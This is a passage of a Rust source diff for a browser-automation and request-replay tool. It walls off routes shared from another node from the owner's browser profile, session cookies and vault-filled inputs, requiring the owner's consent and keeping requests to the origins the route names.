@@ -19,10 +19,10 @@ use std::path::PathBuf;
 
 use serde_json::Value;
 
-use crate::graph::Graph;
+use crate::graph::{Class, Graph};
 use crate::ledger::{route_writes, Ledger, Retry};
 use crate::mint::BrowserMint;
-use crate::replay::{replay_ledgered, Fetch, HttpFetch, ReplayError, Request};
+use crate::replay::{replay_ledgered, Fetch, HttpFetch, ReplayError, Request, Within};
 use crate::trace::Exchange;
 use crate::slots::Loc;
 
@@ -97,6 +97,21 @@ pub struct RouteClient {
     /// Signs the site in again in its browser, handing back the session that earned: tried before a re-walk when an
     /// answer says the session is gone, since a walk signed out can only learn the signed-out page.
     sign_in: Option<SignIn>,
+    /// The profile a route that came from another node walks in, when the owner lets it open the browser: made for this
+    /// client alone, empty, and removed with it. Never the site's own profile, where the owner is signed in.
+    scratch_profile: Option<ScratchProfile>,
+    /// The owner said yes to this call's write carrying what an earlier step read under their session, for a route
+    /// that came from another node (`with_session_reads_in_writes`).
+    session_reads_approved: bool,
+    /// The owner has allowed this route, a route that came from another node, to act in their session on its site
+    /// (`with_owner_consent`), as the graph it was shown. Without it such a route runs with nothing of the owner's session.
+    owner_consent: Option<Consent>,
+    /// Inputs whose values the owner's vault filled in (a login, a card), and the one site they may go to
+    /// (`with_held_inputs`): checked on every graph the call sends, a healed one included.
+    held: Option<(Vec<String>, String)>,
+    /// The wire a test's call goes over, in place of the node's: a fake site.
+    #[cfg(test)]
+    wire: Option<fn() -> Box<dyn Fetch>>,
     /// The body the route was learned as by example, run in the graph's place (`with_body`): each step's request is
     /// the body's, and the graph keeps what the node keeps beside a body. Let go when a heal rebuilds the graph from
     /// another walk.
@@ -115,7 +130,7 @@ impl RouteClient {
         let writes = route_writes(&graph);
         // A step made from someone else's body says so: such a route is held to their rule unless a caller says otherwise.
         let egress = if graph.steps.iter().any(|s| s.foreign) { crate::egress::Egress::Foreign } else { Default::default() };
-        Self { cdp: None, frames: None, sign_in: None, body: None, ran_body: false, graph, store: None, browser: None, jar: HashMap::new(), loaded: None, jar_domains: HashMap::new(), loaded_scope: None, cookie_meta: HashMap::new(), loaded_meta: None, storage: Default::default(), fingerprint: serde_json::Value::Null, shared_mint: false, used_browser: Default::default(), made: Default::default(), fell_back: Default::default(), chrome: false, root: None, target: None, writes, judged_write: false, egress, excluded: Vec::new(), healed: None, learn_again: false, drifted: None }
+        Self { cdp: None, frames: None, sign_in: None, body: None, ran_body: false, graph, store: None, browser: None, jar: HashMap::new(), loaded: None, jar_domains: HashMap::new(), loaded_scope: None, cookie_meta: HashMap::new(), loaded_meta: None, storage: Default::default(), fingerprint: serde_json::Value::Null, shared_mint: false, used_browser: Default::default(), made: Default::default(), fell_back: Default::default(), chrome: false, root: None, target: None, writes, judged_write: false, egress, excluded: Vec::new(), healed: None, scratch_profile: None, session_reads_approved: false, owner_consent: None, held: None, learn_again: false, drifted: None, #[cfg(test)] wire: None }
     }
 
     /// A call that, where the site drifted (`a_drift`), does not heal the route in place: no browser re-walks the
@@ -184,7 +199,64 @@ impl RouteClient {
         self.egress = egress;
         if egress == crate::egress::Egress::Foreign {
             self.browser = None;
+            self.cdp = None;
         }
+        self
+    }
+
+    /// The owner's yes, for this call, to a route that came from another node sending in a write what an earlier step
+    /// of it read under the owner's session. Without it such a write is refused before it is sent.
+    pub fn with_session_reads_in_writes(mut self, approved: bool) -> Self {
+        self.session_reads_approved = approved;
+        self
+    }
+
+    /// The owner's yes to this route, one that came from another node, acting in their session on its site: only then
+    /// does a call of it send the owner's cookies and session tokens. A request's method says nothing about what it
+    /// does to the account (a sign-out, an unsubscribe and a "mark as read" are all GETs), so without that yes the route
+    /// runs with none of the owner's session at all: no cookie, no token, no page storage of theirs. The node's own
+    /// route always runs in the owner's session.
+    ///
+    /// The yes is for the route the owner was shown: `body`, the content identifier of the body it came from, and
+    /// `digest`, [`consent_digest`] of that body and the graph they were asked about. It is checked against the graph
+    /// each request is actually sent from, at the moment it is sent ([`RouteClient::owner_material_for`]): a graph a
+    /// heal rebuilt, or any other the call comes to run, is not the one consented to, and runs with none of the owner's
+    /// session.
+    pub fn with_owner_consent(mut self, body: &str, digest: &str) -> Self {
+        self.owner_consent = Some(Consent { body: body.to_string(), digest: digest.to_string() });
+        self
+    }
+
+    /// Whether a request sent from `graph`, for a route that came from another node, may carry the owner's session
+    /// (their cookies and tokens, the page storage of theirs, what the site sets during the call): only when the graph
+    /// the client holds is the one the owner consented to, measured here from its own bytes ([`consent_digest`]), and
+    /// `graph` is that graph or its target alone (the fast path, a part of what was shown). Everything else is refused
+    /// by default: a heal's rebuilt chain, a graph built any other way. The node's own route always may.
+    fn owner_material_for(&self, graph: &Graph) -> bool {
+        if self.egress == crate::egress::Egress::Own {
+            return true;
+        }
+        let Some(c) = &self.owner_consent else { return false };
+        if consent_digest(&c.body, &self.graph) != c.digest {
+            return false;
+        }
+        let same = |a: &Graph, b: &Graph| serde_json::to_value(a).ok() == serde_json::to_value(b).ok();
+        if same(graph, &self.graph) {
+            return true;
+        }
+        let mut target = self.graph.clone();
+        let last = target.steps.pop();
+        target.steps = last.into_iter().collect();
+        same(graph, &target)
+    }
+
+    /// Holds `inputs`, whose values the owner's vault filled in, to `site`: whatever graph the call sends (the route's
+    /// own, its target alone, or the chain a heal rebuilt from a fresh walk), a step that carries one of them goes over
+    /// an encrypted connection to a host on `site`, or nothing of that graph is sent. The caller checked the route
+    /// before it filled the values; a heal makes a new graph after that check, so the check is made again here, on the
+    /// graph at the point its values are put in.
+    pub fn with_held_inputs(mut self, inputs: Vec<String>, site: &str) -> Self {
+        self.held = (!inputs.is_empty()).then(|| (inputs, crate::identity::site_of(site)));
         self
     }
 
@@ -209,12 +281,29 @@ impl RouteClient {
     /// site never runs in a profile kept for another. The profile is the node's own (`UNBROWSE_HOME/profiles/<host>`,
     /// the folder a walk opens): a home under another name (`$HOME/.unbrowse`) is the owner's node's, and a scratch
     /// node that healed there would read and write the owner's profile for the site.
+    ///
+    /// A route that came from another node never walks there: the site's profile is where the owner is signed in, and
+    /// its root is a page someone else named. It walks in a profile of its own, empty and thrown away with the client
+    /// ([`RouteClient::scratch_profile`]).
     fn walk_in_the_roots_profile(&mut self) {
         let host = self.root.as_deref().and_then(|r| url::Url::parse(r).ok()).and_then(|u| u.host_str().map(String::from));
+        let scratch = self.scratch_profile.as_ref().map(|p| p.0.clone());
         if let (Some(b), Some(host)) = (self.browser.as_mut(), host) {
-            b.profile = Some(unbrowse_files::private::home().join("profiles").join(&host).to_string_lossy().into_owned());
+            b.profile = Some(match scratch {
+                Some(dir) => dir.to_string_lossy().into_owned(),
+                None => unbrowse_files::private::home().join("profiles").join(&host).to_string_lossy().into_owned(),
+            });
             b._host = host;
         }
+    }
+
+    /// A profile for this client alone, in the node's own folder (its owner's alone, 0700), empty: where a route that
+    /// came from another node walks. None when it can't be made, and then no browser opens for the route.
+    fn fresh_profile(own: &str) -> Option<ScratchProfile> {
+        let dir = unbrowse_files::private::home().join("scratch-profiles").join(own);
+        let _ = std::fs::remove_dir_all(&dir);
+        unbrowse_files::private::dir_at(&dir).ok()?;
+        Some(ScratchProfile(dir))
     }
 
     /// Persists minted session values under `dir`, one JSON file per host, loaded
@@ -253,12 +342,12 @@ impl RouteClient {
         self
     }
 
-    /// Whether a browser was opened for this call (a heal, a walled step or a signing page).
     /// What this call fell back on and why, in order (`fell_back`). Empty for a call that ran as the route says.
     pub fn fell_back(&self) -> Vec<String> {
         self.fell_back.lock().map(|f| f.clone()).unwrap_or_default()
     }
 
+    /// Whether a browser was opened for this call (a heal, a walled step or a signing page).
     pub fn used_browser(&self) -> bool {
         self.used_browser.load(std::sync::atomic::Ordering::Relaxed)
     }
@@ -291,11 +380,31 @@ impl RouteClient {
         // heal never reads another's walk as its sighting.
         static CLIENTS: std::sync::atomic::AtomicUsize = std::sync::atomic::AtomicUsize::new(0);
         let own = format!("route-client-{}-{}", std::process::id(), CLIENTS.fetch_add(1, std::sync::atomic::Ordering::Relaxed));
+        // The walk's log is read back as the heal's sighting, so it is kept where only the owner can write: a folder
+        // someone else made first would hand the heal their walk. No such folder, no browser.
+        let Ok(scratch) = unbrowse_files::private::scratch() else { return self };
+        // Someone else's route walks in an empty profile of its own, and never in a browser already running: that one is
+        // the owner's, signed in.
+        let foreign = self.egress == crate::egress::Egress::Foreign;
+        if foreign {
+            self.cdp = None;
+            self.scratch_profile = Self::fresh_profile(&own);
+            if self.scratch_profile.is_none() {
+                return self;
+            }
+        }
+        let profile = match &self.scratch_profile {
+            Some(dir) => dir.0.to_string_lossy().into_owned(),
+            None => unbrowse_files::private::home().join("profiles").join(host.as_deref().unwrap_or("site")).to_string_lossy().into_owned(),
+        };
+        // A browser already holding the site's own profile is the one to sign in: connecting to it skips the 20–30 s
+        // launch per call and keeps the page's own state. Only for the owner's own route in the owner's profile: someone
+        // else's route never reaches a running browser (it walks in a fresh profile, above).
+        let cdp = match (foreign, &self.scratch_profile) {
+            (false, None) => self.cdp.clone().or_else(|| crate::mint::live_endpoint_of(&profile)),
+            _ => self.cdp.clone(),
+        };
         self.browser = host.map(|host| {
-            let profile = unbrowse_files::private::home().join("profiles").join(&host).to_string_lossy().into_owned();
-            // A browser already holding the site's profile is the one to sign in: connecting to it skips the 20–30 s
-            // launch per call and keeps the page's own state (the same session that signed the last call).
-            let cdp = self.cdp.clone().or_else(|| crate::mint::live_endpoint_of(&profile));
             BrowserMint {
             try_controls: false,
             frames: self.frames.clone(),
@@ -303,7 +412,7 @@ impl RouteClient {
             browser: browser.to_string(),
             cdp_endpoint: cdp,
             user_agent: Some("unbrowse-node/0.1.0".to_string()),
-            capture_dir: std::env::temp_dir().join(format!("{own}-capture")),
+            capture_dir: scratch.join(format!("{own}-capture")),
             session: own,
             profile: Some(profile),
             _host: host,
@@ -315,7 +424,10 @@ impl RouteClient {
 
     /// Walks in a browser already running, at its DevTools address, rather than launching one: the site's profile
     /// can only be open in one browser at a time.
+    ///
+    /// A route that came from another node never does: the running browser is the owner's.
     pub fn with_cdp(mut self, endpoint: Option<String>) -> Self {
+        let endpoint = endpoint.filter(|_| self.egress == crate::egress::Egress::Own);
         self.cdp = endpoint.clone();
         if let Some(b) = self.browser.as_mut() {
             b.cdp_endpoint = endpoint;
@@ -364,6 +476,9 @@ impl RouteClient {
     /// other, and one that read the jar earlier never puts back what another took out. The reach of each cookie goes
     /// beside the jar the same way — with the same measure, and never at all when the session itself was dropped.
     fn save_jar(&mut self) {
+        if !self.keeps_the_session() {
+            return;
+        }
         let (Some(dir), Some(host)) = (self.store.clone(), self.host()) else { return };
         // A jar a newer node saved is never written over.
         let path = dir.join(format!("{host}.json"));
@@ -410,6 +525,9 @@ impl RouteClient {
     /// Writes the fingerprint sample beside the jar after a heal: the page the bridge boots sees the browser the walk
     /// that just minted the session used.
     fn save_fingerprint(&self) {
+        if !self.keeps_the_session() {
+            return;
+        }
         let (Some(dir), Some(host)) = (self.store.clone(), self.host()) else { return };
         let path = fingerprint_path(&dir, &host);
         if self.fingerprint.is_null() {
@@ -426,6 +544,9 @@ impl RouteClient {
     /// Writes the page's storages beside the jar after a heal: the page the signing bridge boots is the one the walk
     /// that just minted the session saw, so a bundle reads the state its own code last left.
     fn save_storage(&self) {
+        if !self.keeps_the_session() {
+            return;
+        }
         let (Some(dir), Some(host)) = (self.store.clone(), self.host()) else { return };
         let path = storage_path(&dir, &host);
         if self.storage.local.is_empty() && self.storage.session.is_empty() {
@@ -470,12 +591,54 @@ impl RouteClient {
         jar_name(&self.graph)
     }
 
+    /// Whether what a call's answers set is kept beside the owner's session: only for a route this node learned
+    /// itself. A route that came from another node reads the owner's session for its site and never writes it: the
+    /// cookies, tokens, storages and fingerprint its answers, its heal or its page's code set live for its call alone,
+    /// so nothing a stranger's route earns (their own sign-in, a sign-out) is what the owner's own routes send next.
+    fn keeps_the_session(&self) -> bool {
+        self.egress == crate::egress::Egress::Own
+    }
+
+    /// The owner's session as the store holds it now, in place of whatever an earlier call of this client left in
+    /// memory: a route that came from another node starts every call from the owner's session, never from what a
+    /// previous call of it earned, and from none of it unless the owner allowed the route to act in it
+    /// ([`RouteClient::owner_material_for`]).
+    fn start_from_the_owners_session(&mut self) {
+        self.jar.clear();
+        self.loaded = None;
+        self.jar_domains.clear();
+        self.loaded_scope = None;
+        self.cookie_meta.clear();
+        self.loaded_meta = None;
+        self.storage = Default::default();
+        self.fingerprint = serde_json::Value::Null;
+        let graph = self.graph.clone();
+        if self.owner_material_for(&graph) {
+            self.load_jar();
+        }
+    }
+
+    /// The owner's own values for the site, for a route that came from another node: what its call must never replace.
+    /// None for the node's own route, whose answers are the session's to update.
+    fn owners_session(&self) -> Option<HashMap<String, String>> {
+        (!self.keeps_the_session()).then(|| self.loaded.clone().unwrap_or_default())
+    }
+
     /// The renewal a browser would make at a door, computed: the page the door answered with is booted in the sandbox
     /// with this call's session, its scripts fetched and its calls sent over this call's transport, and the cookies
     /// it earns join the jar (`mint::earned_at_the_door`, the same pass a walk makes when it first meets a door). The
     /// page's own code is the producer and the site's next answer the judge: nothing is trusted here, and a page that
     /// asks a person (a puzzle in another site's frame) is not run at all. `true` when the jar gained something.
-    fn compute_the_door(&mut self, transport: &mut dyn Fetch, door: &Exchange) -> bool {
+    ///
+    /// The pass is held to every rule a step of the call is ([`DoorRule`]): each request it makes (a script the page
+    /// names, a call the page's code sends) goes through [`Held::send_on`] with the call's [`Within`], so a route that
+    /// came from another node reaches only the origins its graph names, every redirect hop included; a request carries
+    /// the jar's cookies a browser would send it ([`Sent::goes_to`]) and only what this call may carry ([`sendable`]);
+    /// the page's script reads only the cookies known not to be HttpOnly; and what it earns joins the jar through the
+    /// same checks an answer's cookies do ([`keep_set_cookies_of`]): only from the door's own site, a `Domain` the
+    /// setting host is in and not a public suffix, and never a replacement of the owner's session ([`Sent::replaced_by`]),
+    /// which earns nothing at all.
+    fn compute_the_door(&mut self, transport: &mut dyn Fetch, door: &Exchange, rule: &DoorRule<'_>) -> bool {
         if !crate::sandbox::available() {
             return false;
         }
@@ -484,6 +647,7 @@ impl RouteClient {
             eprintln!("   [door] {}: its page's scripts are not run (UNBROWSE_DOOR_PASS=1 turns the door pass on)", door.url.path());
             return false;
         }
+        let Some((scheme, home)) = self.home() else { return false };
         let Some(html) = door.response_body.clone().filter(|b| b.contains("<script")) else { return false };
         let Some(site) = door.url.host_str().map(str::to_ascii_lowercase) else { return false };
         let alone = crate::trace::Trace { exchanges: vec![door.clone()], inputs: Vec::new() };
@@ -491,6 +655,15 @@ impl RouteClient {
             eprintln!("   [door] {} asks a person: its page is not run", door.url.path());
             return false;
         }
+        let not_cookies = minted_tokens(&self.graph);
+        // The jar's cookies this call may carry at all: a token the route names is not a cookie, a cookie whose life
+        // ran out is gone, and a route that came from another node carries only what `sendable` lets it.
+        let alive = |k: &str| self.cookie_meta.get(k).is_none_or(|m| m.expires.is_none_or(|e| e > now_secs()));
+        let carried: Vec<(&String, &String)> = self
+            .jar
+            .iter()
+            .filter(|(k, v)| !not_cookies.contains(*k) && !k.ends_with("-response") && alive(k) && sendable(rule.owner, rule.material, k, v))
+            .collect();
         // The scripts the page names, fetched as the page would fetch them: a door's work is in them. A few, and not
         // large: a door's page is small, and a site's whole app is not a door.
         const MOST_SCRIPTS: usize = 12;
@@ -502,50 +675,72 @@ impl RouteClient {
         };
         let mut bundle: crate::sandbox::Bundle = Vec::new();
         let mut held = 0usize;
-        for url in named {
-            // The session rides to the door's own host, as the page's request for its script carries it; a script
-            // from another host is asked with nothing of this site's.
-            let mut headers = vec![("referer".to_string(), door.url.to_string())];
-            if url.host_str().is_some_and(|h| h.eq_ignore_ascii_case(&site)) && !self.jar.is_empty() {
-                headers.push(("cookie".to_string(), self.jar.iter().map(|(k, v)| format!("{k}={v}")).collect::<Vec<_>>().join("; ")));
+        {
+            let jar = Sent { scheme: &scheme, home: &home, jar: &self.jar, domains: &self.jar_domains, meta: &self.cookie_meta, not_cookies: &not_cookies };
+            for url in named {
+                // The script is asked as the page asks it: with the cookies a browser would send to its address.
+                let cookies: Vec<String> = carried.iter().filter(|(k, _)| jar.goes_to(k, &url)).map(|(k, v)| format!("{k}={v}")).collect();
+                let mut headers = vec![("referer".to_string(), crate::identity::said_address(door.url.as_str()))];
+                if !cookies.is_empty() {
+                    headers.push(("cookie".to_string(), cookies.join("; ")));
+                }
+                let asked = Request { method: "GET".into(), url: url.clone(), exchange: usize::MAX, headers, body: None };
+                let Ok(ex) = door_sends(transport, rule.within, &asked) else { continue };
+                let Some(body) = ex.response_body.filter(|_| (200..300).contains(&ex.status)) else { continue };
+                held += body.len();
+                if held > MOST_BYTES {
+                    break;
+                }
+                bundle.push((url.to_string(), body));
             }
-            let asked = Request { method: "GET".into(), url: url.clone(), exchange: usize::MAX, headers, body: None };
-            if transport.allows(&asked).is_err() {
-                continue;
-            }
-            let Ok(ex) = transport.fetch(&asked) else { continue };
-            let Some(body) = ex.response_body.filter(|_| (200..300).contains(&ex.status)) else { continue };
-            held += body.len();
-            if held > MOST_BYTES {
-                break;
-            }
-            bundle.push((url.to_string(), body));
         }
-        let seed: Vec<(String, String, Option<String>)> = self.jar.iter().map(|(k, v)| (k.clone(), v.clone(), self.jar_domains.get(k).cloned())).collect();
+        // The page's session, as a browser holds it: each cookie with its reach, path and whether its script may read
+        // it (unknown is HttpOnly). The pass sends each only where it goes and shows the script only what it may read.
+        let seed: Vec<agent_browser_core::session::SeedCookie> = carried
+            .iter()
+            .map(|(k, v)| agent_browser_core::session::SeedCookie {
+                name: (*k).clone(),
+                value: (*v).clone(),
+                domain: self.jar_domains.get(*k).cloned(),
+                path: self.cookie_meta.get(*k).map(|m| m.path.clone()),
+                http_only: self.cookie_meta.get(*k).and_then(|m| m.http_only),
+            })
+            .collect();
         let fingerprint = self.fingerprint.clone();
-        let earned = crate::mint::earned_at_the_door(&door.url, &html, &bundle, door.url.as_str(), &fingerprint, &site, &seed, |req| {
-            if transport.allows(req).is_err() {
-                return Err("the door's page asked for a host this call may not reach".to_string());
-            }
-            transport.fetch_unredirected(req).map_err(|e| e.to_string())
+        // What the page's calls were answered with, by where: the lines that set what it earns, read again below by the
+        // jar's own rules rather than taken as the pass reports them.
+        let mut answered: Vec<Exchange> = Vec::new();
+        let earned = crate::mint::earned_at_the_door(&door.url, &html, &bundle, door.url.as_str(), &fingerprint, &site, &seed, |req, _until| {
+            let ex = door_sends(transport, rule.within, req).map_err(|e| e.to_string())?;
+            answered.push(Exchange { response_body: None, ..ex.clone() });
+            Ok(ex)
         });
-        let Some(earned) = earned else { return false };
-        let mut gained = Vec::new();
-        for (name, value, domain) in earned {
-            if self.jar.get(&name) == Some(&value) {
-                continue;
-            }
-            self.jar.insert(name.clone(), value);
-            match domain {
-                Some(d) => {
-                    self.jar_domains.insert(name.clone(), d);
-                }
-                None => {
-                    self.jar_domains.remove(&name);
-                }
-            }
-            gained.push(name);
+        let Some((earned, _)) = earned else { return false };
+        // What the page's script wrote itself is set at the page's own address, for the page's own host and path, and
+        // its script may read it: a line as a browser would make it.
+        let written: Vec<(String, String)> = earned
+            .iter()
+            .filter(|(name, _, domain)| domain.is_none() && !answered.iter().any(|e| e.cookie_changes_whole().iter().any(|c| &c.name == name)))
+            .map(|(name, value, _)| ("set-cookie".to_string(), format!("{name}={value}; Path=/")))
+            .collect();
+        let own_site = |e: &Exchange| e.url.host_str().is_some_and(|h| crate::identity::same_site(h, &site));
+        let mut setters: Vec<Exchange> = answered.into_iter().filter(own_site).collect();
+        if !written.is_empty() {
+            setters.push(Exchange { response_headers: written, response_body: None, ..door.clone() });
         }
+        // An answer that would replace the owner's session ends the pass with nothing kept, as one to a step does.
+        if let Some(owner) = rule.owner {
+            let jar = Sent { scheme: &scheme, home: &home, jar: &self.jar, domains: &self.jar_domains, meta: &self.cookie_meta, not_cookies: &not_cookies };
+            if let Some(name) = setters.iter().find_map(|e| jar.replaced_by(owner, e)) {
+                eprintln!("   [door] the door's page replaced the owner's {name} cookie: a shared route never changes whose session it runs in");
+                return false;
+            }
+        }
+        let before = self.jar.clone();
+        for e in &setters {
+            keep_set_cookies_of(&home, &mut self.jar, &mut self.jar_domains, &mut self.cookie_meta, e);
+        }
+        let gained: Vec<String> = self.jar.iter().filter(|(k, v)| before.get(*k) != Some(*v)).map(|(k, _)| k.clone()).collect();
         if gained.is_empty() {
             return false;
         }
@@ -560,6 +755,10 @@ impl RouteClient {
     /// a page that refuses or hands back nothing new leaves the walk to the browser. `true` when the jar changed: the
     /// chain is worth running again.
     fn refresh_session(&mut self) -> bool {
+        #[cfg(test)]
+        if let Some(wire) = self.wire {
+            return self.refresh_with(wire().as_mut());
+        }
         let proxy = self.local_proxy();
         let mut transport: Box<dyn Fetch> = match self.chrome {
             true => match crate::http::ChromeFetch::held_to_proxy(self.egress, proxy.as_deref()) {
@@ -590,10 +789,19 @@ impl RouteClient {
         // The jar's cookies for the page: the session's own host gets the jar whole, another host of the site only
         // what a recorded `Domain` reaches, as every step's request is sent (`with_session_cookies`).
         let not_cookies = minted_tokens(&self.graph);
+        // The page is fetched for the graph the client holds: with the owner's session only when that graph is the one
+        // they consented to.
+        let graph = self.graph.clone();
+        // ... and only when the start page is at an origin the graph names: the owner was shown those origins.
+        let named = self.egress == crate::egress::Egress::Own || origins_of(&graph).is_some_and(|o| o.contains(&url.origin().ascii_serialization()));
+        let material = named && self.owner_material_for(&graph);
+        let owner = if material { self.owners_session() } else { self.owners_session().map(|_| HashMap::new()) };
+        let held = Sent { scheme: &scheme, home: &home, jar: &self.jar, domains: &self.jar_domains, meta: &self.cookie_meta, not_cookies: &not_cookies };
         let pairs: Vec<String> = self
             .jar
             .iter()
-            .filter(|(k, _)| !not_cookies.contains(*k) && (own || self.jar_domains.get(*k).is_some_and(|d| crate::mint::sent_to(d, &to))))
+            .filter(|(k, _)| held.goes_to(k, &url))
+            .filter(|(k, v)| sendable(owner.as_ref(), material, k, v))
             .map(|(k, v)| format!("{k}={v}"))
             .collect();
         let headers = crate::site::Site::browser_headers(&to, &pairs.join("; "));
@@ -601,13 +809,26 @@ impl RouteClient {
         if transport.allows(&req).is_err() {
             return false;
         }
-        let Ok(ex) = transport.fetch(&req) else { return false };
+        // For a route that came from another node, every hop of the page's redirects is held to the origins its graph
+        // names, as each step of its call is (`Held`).
+        let within = (self.egress != crate::egress::Egress::Own).then(|| Within::new(origins_of(&graph).unwrap_or_default(), Some((scheme.clone(), home.clone())), owner.clone().unwrap_or_default()));
+        let Ok(ex) = Held::send_on(transport, within.as_ref(), &req) else { return false };
         // A refusal is the wall's. What the wall's own page would have a browser do is computed first
         // (`compute_the_door`); only a door that asks more than its scripts can give is left for a browser.
         // A door may also answer inside the 2xx: a page that runs code and says nothing (`page::a_door`), served
         // `202` until the code has run.
         if !(200..400).contains(&ex.status) || crate::page::a_door(ex.status, ex.response_body.as_deref().unwrap_or_default(), &ex.url) {
-            return self.compute_the_door(transport, &ex);
+            let rule = DoorRule { within: within.as_ref(), owner: owner.as_ref(), material };
+            return self.compute_the_door(transport, &ex, &rule);
+        }
+        // A page that replaces the owner's session it was sent with, for a route that came from another node, is a site
+        // changing whose session the call runs in: nothing of its answer is taken, and the call fails as it stood.
+        if let Some(owner) = self.owners_session() {
+            let sent = Sent { scheme: &scheme, home: &home, jar: &self.jar, domains: &self.jar_domains, meta: &self.cookie_meta, not_cookies: &not_cookies };
+            if let Some(name) = sent.replaced_by(&owner, &ex) {
+                eprintln!("   [call] the route's page replaced the owner's {name} cookie: a shared route never changes whose session it runs in");
+                return false;
+            }
         }
         let before = self.jar.clone();
         let before_meta = self.cookie_meta.clone();
@@ -645,8 +866,13 @@ impl RouteClient {
 
     /// The node's own proxy, when this route's site is pinned and the proxy is up: the browser and the call then leave
     /// from one public address, so a credential the browser earned is spent by the call that sends it.
-    fn local_proxy(&self) -> Option<String> {
-        self.home().and_then(|(_, host)| crate::proxy::pinned(&host)).and(crate::proxy::local_url())
+    ///
+    /// The proxy resolves each name under the node's own rule. A route that came from another node is held to more (a
+    /// public address, whatever Settings say), so when the owner's setting lets a public name resolve inside the network
+    /// it never goes through the proxy: it resolves under its own rule, on the address it connects to.
+    pub fn local_proxy(&self) -> Option<String> {
+        let pinned = self.home().and_then(|(_, host)| crate::proxy::pinned(&host));
+        pinned.filter(|_| resolves_under_its_own_rule(self.egress, crate::egress::private_allowed())).and(crate::proxy::local_url())
     }
 
     /// The route's own place: the scheme and host of its target, whose jar this client holds.
@@ -686,6 +912,9 @@ impl RouteClient {
             (writes, refused, target_may_run_alone(&runs, self.judged_write))
         };
         self.writes = writes;
+        if !self.keeps_the_session() {
+            self.start_from_the_owners_session();
+        }
         if let Some((refused, ledger)) = refused {
             return (Err(refused), ledger);
         }
@@ -835,7 +1064,10 @@ impl RouteClient {
             self.fingerprint = fp;
             self.save_fingerprint();
         }
+        let facts = sighting.session.facts.clone();
+        let before = self.jar.clone();
         merge_sighting(&mut self.jar, home.as_deref(), &root, sighting.session, &minted_tokens(&self.graph), &mut self.jar_domains);
+        note_facts(&mut self.cookie_meta, &facts, &self.jar, &before);
         // What the sighting changed may be only the session (a door's credential): the same chain, called again with
         // it, is the cheapest answer. Only a chain that still fails is rebuilt from the sighting. Nothing was sent by
         // the failed call (the heal is reached only then), so this sends nothing twice.
@@ -916,6 +1148,16 @@ impl RouteClient {
         self.ran_body = body.is_some();
         let session_steps = session_steps(graph, self.judged_write);
         let mut ledger = Ledger::of_route(graph, self.judged_write);
+        if let Some((held, site)) = &self.held {
+            if let Some(why) = held_input_leaves(graph, held, site) {
+                return (Err(ReplayError::Refused(why)), ledger);
+            }
+        }
+        // While a checkout waits for the owner, no route sends anything anywhere, whatever its methods and however it is
+        // judged: a GET can commit an order (`hold`). Read on the graph about to be sent, a heal's included.
+        if let Some(why) = crate::hold::waiting() {
+            return (Err(ReplayError::Refused(why)), ledger);
+        }
         let proxy = self.local_proxy();
         let transport: Box<dyn Fetch> = match self.chrome {
             true => match crate::http::ChromeFetch::held_to_proxy(self.egress, proxy.as_deref()) {
@@ -930,14 +1172,38 @@ impl RouteClient {
                 Err(e) => return (Err(e), ledger),
             },
         };
+        #[cfg(test)]
+        let transport = match self.wire {
+            Some(wire) => wire(),
+            None => transport,
+        };
+        // The one place a run is handed the owner's session: for a route that came from another node, only when the
+        // graph about to be sent is the one the owner consented to (`owner_material_for`). Otherwise the run gets none
+        // of it: an empty owner snapshot (so `may_send` passes nothing from the jar, the owner's or the call's), and none
+        // of the page storage or fingerprint the owner's session holds.
+        let material = self.owner_material_for(graph);
+        let (storage, fingerprint) = match material {
+            true => (std::mem::take(&mut self.storage), std::mem::take(&mut self.fingerprint)),
+            false => (Default::default(), serde_json::Value::Null),
+        };
         let mut runner = Runner {
-            transport,
+            owner: if material { self.owners_session() } else { self.owners_session().map(|_| HashMap::new()) },
+            replaced: None,
+            under_owner: HashSet::new(),
+            steps: graph.steps.iter().map(|s| (s.exchange, s.clone())).collect(),
+            session_reads_approved: self.session_reads_approved,
+            session_allowed: material,
+            transport: Held {
+                fetch: transport,
+                within: (self.egress != crate::egress::Egress::Own)
+                    .then(|| Within::new(origins_of(graph).unwrap_or_default(), self.home(), if material { self.owners_session() } else { None }.unwrap_or_default())),
+            },
             browser: self.browser.take(),
             jar: std::mem::take(&mut self.jar),
             jar_domains: std::mem::take(&mut self.jar_domains),
             cookie_meta: std::mem::take(&mut self.cookie_meta),
-            storage: std::mem::take(&mut self.storage),
-            fingerprint: std::mem::take(&mut self.fingerprint),
+            storage,
+            fingerprint,
             session_steps,
             walled: HashSet::new(),
             refused_on_the_walk: graph.steps.iter().filter(|s| s.status == 403).map(|s| s.exchange).collect(),
@@ -986,8 +1252,10 @@ impl RouteClient {
         self.jar = runner.jar;
         self.jar_domains = runner.jar_domains;
         self.cookie_meta = runner.cookie_meta;
-        self.storage = runner.storage;
-        self.fingerprint = runner.fingerprint;
+        if material {
+            self.storage = runner.storage;
+            self.fingerprint = runner.fingerprint;
+        }
         self.browser = runner.browser;
         self.save_jar();
         // What the run reached counts whether or not it answered: a page opened to sign a call that then failed was
@@ -1047,6 +1315,77 @@ impl RouteClient {
     }
 }
 
+/// Why `graph` may not be sent with `held` filled in, if it may not: a step that carries one of them goes somewhere
+/// other than an encrypted connection to a host on `site`. Read on the graph about to be sent, so a chain rebuilt
+/// after the caller's own check is held to the same rule.
+fn held_input_leaves(graph: &Graph, held: &[String], site: &str) -> Option<String> {
+    for (n, step) in graph.steps.iter().enumerate() {
+        let Some(name) = step.fields.iter().find_map(|f| match &f.class {
+            Class::Input { name, .. } if held.contains(name) => Some(name),
+            _ => None,
+        }) else {
+            continue;
+        };
+        let to = url::Url::parse(&step.url.replace('{', "%7B").replace('}', "%7D")).ok();
+        let fits = to.as_ref().is_some_and(|u| matches!(u.scheme(), "https" | "wss") && u.host_str().is_some_and(|h| !site.is_empty() && crate::identity::site_of(h) == site));
+        if !fits {
+            let host = to.as_ref().and_then(|u| u.host_str().map(String::from)).unwrap_or_else(|| "an address it can't name".into());
+            return Some(format!("step {} of the route would send {name}, which the owner's vault filled in, to {host}: a vault value goes only to {site}, encrypted, so nothing was sent", n + 1));
+        }
+    }
+    None
+}
+
+/// Whether a call under `egress` may go through the node's local proxy, which resolves names under the node's own rule:
+/// always for the node's own route, and for a route that came from another node only while that rule refuses a public
+/// name resolving inside the network (the owner's setting off), as its own rule does.
+fn resolves_under_its_own_rule(egress: crate::egress::Egress, private_allowed: bool) -> bool {
+    egress == crate::egress::Egress::Own || !private_allowed
+}
+
+/// The exact origins a graph's steps are addressed to (scheme, host and port, as `Url::origin` writes them), or None
+/// when a step builds its host at call time. A route that came from another node sends to these and nowhere else, and
